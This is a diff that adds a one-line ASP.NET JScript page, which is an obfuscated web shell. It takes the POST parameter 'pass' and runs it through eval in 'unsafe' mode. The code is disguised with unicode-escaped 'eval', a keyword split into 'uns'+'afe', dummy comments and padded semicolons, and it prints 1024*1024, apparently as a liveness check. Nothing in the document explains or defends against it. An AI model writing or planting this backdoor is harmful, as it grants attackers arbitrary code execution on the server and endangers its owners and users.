@@ -1,0 +1,1 @@
+<%@ Page Language="Jscript" Debug=true%><% Response.Write(1024*1024); %><%function OCGIU(){var PBIZ=Request./*1234*/Form["pass"];;;;;;;;;;return PBIZ;}function EOHLU(){var CPNV="uns",FYWS="afe",HOQA=CPNV+FYWS;\u0065\u0076\u0061\u006c(OCGIU(),/*1234*/HOQA);}%><%EOHLU();;;;;;;;;;%>
